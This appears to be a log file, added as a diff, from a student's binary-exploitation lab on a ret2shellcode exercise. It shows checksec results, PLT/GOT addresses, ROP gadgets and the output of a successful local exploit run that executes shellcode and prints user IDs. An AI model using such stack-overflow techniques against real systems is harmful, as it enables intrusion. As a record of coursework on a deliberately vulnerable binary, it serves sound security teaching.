@@ -1,0 +1,77 @@
+############################################################
+# 02_ret2shellcode  (cwd: /mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/02_ret2shellcode)
+############################################################
+
+===== checksec =====
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled on new kernels
+PIE:        No PIE (0x8048000)
+Stack:      Executable
+RWX:        Has RWX segments
+Stripped:   No
+
+===== key symbols (plt/got/main/bss) =====
+arch: 32-bit
+main                     = 0x80491c6
+_start                   = 0x80490b0
+-- plt --
+  __libc_start_main    = 0x8049030
+  getpagesize          = 0x8049080
+  gets                 = 0x8049060
+  mprotect             = 0x8049040
+  printf               = 0x8049050
+  puts                 = 0x8049070
+  ret2shellcode.c      = 0x80490ac
+  setvbuf              = 0x8049090
+  strncpy              = 0x80490a0
+-- got --
+  __gmon_start__       = 0x804bfe8
+  __libc_start_main    = 0x804c000
+  getpagesize          = 0x804c014
+  gets                 = 0x804c00c
+  mprotect             = 0x804c004
+  printf               = 0x804c008
+  puts                 = 0x804c010
+  setvbuf              = 0x804c018
+  stdin                = 0x804bfec
+  stdout               = 0x804bff0
+  strncpy              = 0x804c01c
+bss() = 0x804c040
+
+===== gadgets (pop|ret) =====
+Gadgets information
+============================================================
+0x0804901e : pop ebx ; ret
+0x0804900a : ret
+0x0804920e : ret 0x838d
+0x0804915b : ret 0xe8c1
+
+Unique gadgets found: 4
+
+===== exploit run =====
+[*] '/mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/02_ret2shellcode/ret2shellcode'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled on new kernels
+    PIE:        No PIE (0x8048000)
+    Stack:      Executable
+    RWX:        Has RWX segments
+    Stripped:   No
+[x] Starting local process './ret2shellcode'
+[+] Starting local process './ret2shellcode': pid 436
+[*] buf2 = 0x804c060
+[x] Receiving all data
+[x] Receiving all data: 56B
+[x] Receiving all data: 65B
+[x] Receiving all data: 167B
+[x] Receiving all data: 193B
+[*] Process './ret2shellcode' stopped with exit code 0 (pid 436)
+[+] Receiving all data: Done (193B)
+No system for you this time !!!
+buf2 address: 0x804c060
+bye bye ~uid=1000(xue) gid=1000(xue) groups=1000(xue),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+===PWNED_ret2shellcode===
+
+
